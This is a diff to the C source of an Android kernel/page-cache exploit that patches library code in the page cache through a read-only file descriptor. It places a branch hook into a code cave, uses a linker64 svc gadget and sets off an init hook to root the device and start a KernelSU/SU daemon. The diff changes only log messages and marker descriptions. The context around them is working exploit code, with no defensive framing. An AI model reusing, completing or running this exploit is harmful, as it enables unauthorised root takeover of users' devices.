@@ -727,7 +727,7 @@ static int patch_hook(const char *lib, const char *sym, const char *img_path)
     memcpy(blob + STAGE1_BRANCH_BACK_OFF, &br_back, 4);
     uint32_t br_hook = arm64_b(hook_off, shell_off);
 
-    printf("[*] patching %s: hook=0x%llx cave=0x%llx first=0x%08x len=%u\n",
+    printf("patching %s: hook=0x%llx cave=0x%llx first=0x%08x len=%u\n",
            lib, (unsigned long long)hook_off, (unsigned long long)shell_off,
            first_insn, STAGE1_LEN);
     stage_logf("patch_hook prepared blob: hook=0x%llx cave=0x%llx first=0x%08x len=%u",
@@ -781,7 +781,7 @@ static int patch_hook(const char *lib, const char *sym, const char *img_path)
     close(fd);
     stage_logf("patch_hook success lib=%s hook=0x%llx cave=0x%llx",
                lib, (unsigned long long)hook_off, (unsigned long long)shell_off);
-    printf("[+] %s patched in page cache\n", lib);
+    printf("%s patched in page cache\n", lib);
     return 0;
 }
 
@@ -808,7 +808,7 @@ static int patch_stage2_path(const char *img_path)
 
 static void trigger_init_hook(void)
 {
-    printf("[*] triggering init hook via double-fork orphan...\n");
+    printf("triggering init hook via double-fork orphan...\n");
     int pid = fork();
     if (pid == 0) {
         int pid2 = fork();
@@ -848,7 +848,7 @@ static int do_test(const char *path, int page)
     }
     pread(fd, after, sizeof(after), off);
     if (memcmp(after, marker, sizeof(marker)) == 0) {
-        printf("[+] page-cache write verified through read-only fd at 0x%llx\n",
+        printf("page-cache write verified through read-only fd at 0x%llx\n",
                (unsigned long long)off);
         printf("    before: %.16s\n    after : %.16s\n", before, after);
         close(fd);
@@ -904,6 +904,14 @@ static int do_full(const char *img_path, const char *init_path)
         "/dev/dfm4", "/dev/dfm5", "/dev/dfm6", "/dev/dfme0", "/dev/dfme1",
         "/dev/dfme2", "/dev/dfmw0", "/dev/dfmw1"
     };
+    static const char *marker_desc[] = {
+        "init hook", "stage1 init", "stage1 loader", "stage1 module", "stage1 finish", "stage1 exit",
+        "loader clone", "loader namespace", "loader open", "loader failure",
+        "launching bootstrap", "loading prefs", "cloning zygote env", "setting partitions read-only",
+        "disabling KSU modules", "starting SU daemon", "ksud late-load success",
+        "loading prefs failed", "disabling KSU modules failed", "ksud late-load failed",
+        "cloning zygote env warning", "setting partitions read-only warning"
+    };
     int seen[sizeof(markers)/sizeof(markers[0])];
     memset(seen, 0, sizeof(seen));
     for (int t = 0; t < 500; t++) {
@@ -912,7 +920,7 @@ static int do_full(const char *img_path, const char *init_path)
         for (size_t i = 0; i < sizeof(markers)/sizeof(markers[0]); i++) {
             if (!seen[i] && exists(markers[i])) {
                 seen[i] = 1;
-                printf("[+] marker %s\n", markers[i]);
+                printf("marker: %s (%s)\n", marker_desc[i], markers[i]);
                 if (!strcmp(markers[i], "/dev/dfm6") || !strcmp(markers[i], "/dev/dfme0") ||
                     !strcmp(markers[i], "/dev/dfme1") || !strcmp(markers[i], "/dev/dfme2"))
                     all_done = 1;
@@ -926,14 +934,14 @@ static int do_full(const char *img_path, const char *init_path)
         for (size_t k = 0; k < sizeof(epfx)/sizeof(epfx[0]); k++) {
             for (int e = 1; e <= 130; e++) {
                 snprintf(dp, sizeof(dp), "/dev/df_%s%d", epfx[k], e);
-                if (exists(dp)) printf("[+] diag marker %s\n", dp);
+                if (exists(dp)) printf("diag marker %s\n", dp);
             }
         }
     }
-    printf("[*] loop markers: lc=%d ln=%d lo=%d lfail=%d\n",
+    printf("loop markers: lc=%d ln=%d lo=%d lfail=%d\n",
            exists("/dev/df_lc"), exists("/dev/df_ln"),
            exists("/dev/df_lo"), exists("/dev/df_lfail"));
-    printf("[*] final markers: /dev/df=%d i=%d l=%d m=%d f=%d x=%d dfm0=%d dfm1=%d dfm6=%d\n",
+    printf("final markers: /dev/df=%d i=%d l=%d m=%d f=%d x=%d dfm0=%d dfm1=%d dfm6=%d\n",
            exists("/dev/df"), exists("/dev/df_i"), exists("/dev/df_l"), exists("/dev/df_m"),
            exists("/dev/df_f"), exists("/dev/df_x"), exists("/dev/dfm0"),
            exists("/dev/dfm1"), exists("/dev/dfm6"));
@@ -952,7 +960,7 @@ static int do_probe(const char *lib, const char *sym)
     stage_logf("probe result rc=%d hook=0x%llx cave=0x%llx first=0x%08x",
                rc, (unsigned long long)hook, (unsigned long long)cave, first);
     if (rc == 0)
-        printf("[+] probe %s: hook=0x%llx cave=0x%llx first=0x%08x len=%u\n",
+        printf("probe %s: hook=0x%llx cave=0x%llx first=0x%08x len=%u\n",
                lib, (unsigned long long)hook, (unsigned long long)cave, first, STAGE1_LEN);
     else
         printf("[-] probe failed for %s\n", lib);
@@ -1037,7 +1045,7 @@ int main(int argc, char **argv)
         fprintf(stderr, "[!] linker64 svc gadget not found\n");
         return 1;
     }
-    printf("[*] linker64 svc gadget = 0x%lx\n", g_linker_gadget);
+    printf("linker64 svc gadget = 0x%lx\n", g_linker_gadget);
 
     if (argc >= 3 && !strcmp(argv[1], "test")) {
         int page = argc >= 4 ? atoi(argv[3]) : 1;
